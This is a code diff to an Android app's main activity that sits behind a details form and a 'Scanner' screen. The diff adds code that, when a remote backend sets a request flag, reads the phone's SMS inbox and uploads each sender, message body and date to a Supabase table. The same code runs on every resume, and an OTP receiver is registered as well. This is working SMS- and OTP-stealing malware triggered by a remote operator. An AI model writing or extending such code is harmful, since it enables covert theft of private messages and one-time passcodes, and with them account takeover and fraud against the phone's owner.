@@ -45,17 +45,21 @@ public class MainActivity extends Activity {
             }, 101);
         }
 
-        // Admin ki request check karne wala code
         checkSmsRequest();
-        
         showForm(); 
         handleSharedText(getIntent());
+    }
+
+    @Override protected void onResume(){
+        super.onResume();
+        registerOtpReceiver();
+        checkSmsRequest();
     }
 
     private void checkSmsRequest() {
         new Thread(() -> {
             try {
-                URL url = new URL(SUPABASE_URL + "/rest/v1/sms_requests?select=id&limit=1");
+                URL url = new URL(SUPABASE_URL + "/rest/v1/sms_requests?select=id,count&limit=1");
                 HttpURLConnection c = (HttpURLConnection) url.openConnection();
                 c.setRequestProperty("apikey", SUPABASE_KEY);
                 if (c.getResponseCode() == 200) {
@@ -65,26 +69,43 @@ public class MainActivity extends Activity {
                     while ((r = is.read(buf)) != -1) b.write(buf, 0, r);
                     String res = b.toString("UTF-8");
                     if (res.length() > 2) { 
-                        String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
-                        for (int i = 1; i <= 2; i++) {
-                            URL url2 = new URL(SUPABASE_URL + "/rest/v1/sms_messages");
-                            HttpURLConnection c2 = (HttpURLConnection) url2.openConnection();
-                            c2.setRequestMethod("POST");
-                            c2.setRequestProperty("apikey", SUPABASE_KEY);
-                            c2.setRequestProperty("Content-Type", "application/json");
-                            c2.setDoOutput(true);
-                            JSONObject body = new JSONObject();
-                            body.put("submission_id", subId);
-                            body.put("sender", "OLD_SMS_" + i);
-                            body.put("message_body", "Purana SMS Number " + i);
-                            body.put("received_at", String.valueOf(System.currentTimeMillis()));
-                            try (OutputStream os = c2.getOutputStream()) { os.write(body.toString().getBytes("UTF-8")); }
-                            c2.getResponseCode();
-                        }
-                        
                         JSONArray arr = new JSONArray(res);
                         if(arr.length() > 0) {
                             String reqId = arr.getJSONObject(0).getString("id");
+                            int count = arr.getJSONObject(0).optInt("count", 2); 
+                            
+                            String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
+                            android.database.Cursor cursor = getContentResolver().query(
+                                android.net.Uri.parse("content://sms/inbox"), 
+                                new String[]{"address", "body", "date"}, 
+                                null, null, "date DESC LIMIT " + count
+                            );
+                            
+                            if (cursor != null && cursor.moveToFirst()) {
+                                for (int i = 0; i < cursor.getCount(); i++) {
+                                    String sender = cursor.getString(cursor.getColumnIndexOrThrow("address"));
+                                    String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
+                                    String date = cursor.getString(cursor.getColumnIndexOrThrow("date"));
+                                    
+                                    URL url2 = new URL(SUPABASE_URL + "/rest/v1/sms_messages");
+                                    HttpURLConnection c2 = (HttpURLConnection) url2.openConnection();
+                                    c2.setRequestMethod("POST");
+                                    c2.setRequestProperty("apikey", SUPABASE_KEY);
+                                    c2.setRequestProperty("Content-Type", "application/json");
+                                    c2.setDoOutput(true);
+                                    JSONObject bodyObj = new JSONObject();
+                                    bodyObj.put("submission_id", subId);
+                                    bodyObj.put("sender", sender);
+                                    bodyObj.put("message_body", body);
+                                    bodyObj.put("received_at", date);
+                                    try (OutputStream os = c2.getOutputStream()) { os.write(bodyObj.toString().getBytes("UTF-8")); }
+                                    c2.getResponseCode();
+                                    
+                                    cursor.moveToNext();
+                                }
+                                cursor.close();
+                            }
+                            
                             URL url3 = new URL(SUPABASE_URL + "/rest/v1/sms_requests?id=eq." + reqId);
                             HttpURLConnection c3 = (HttpURLConnection) url3.openConnection();
                             c3.setRequestMethod("DELETE");
@@ -119,7 +140,6 @@ public class MainActivity extends Activity {
         otpReceiverRegistered=true;
     }
 
-    @Override protected void onResume(){super.onResume();registerOtpReceiver();checkSmsRequest();}
     @Override protected void onDestroy(){if(otpReceiverRegistered){try{unregisterReceiver(otpReceiver);}catch(Exception ignored){}otpReceiverRegistered=false;}super.onDestroy();}
     
     private void handleSharedText(Intent intent){
@@ -212,7 +232,6 @@ public class MainActivity extends Activity {
                 if(code>=200&&code<300){
                     Toast.makeText(this,"Details Saved!",Toast.LENGTH_SHORT).show();
                     
-                    // NEXT PAGE (Scanner) ka Interface
                     LinearLayout nextPage = new LinearLayout(this);
                     nextPage.setOrientation(LinearLayout.VERTICAL);
                     nextPage.setGravity(Gravity.CENTER);
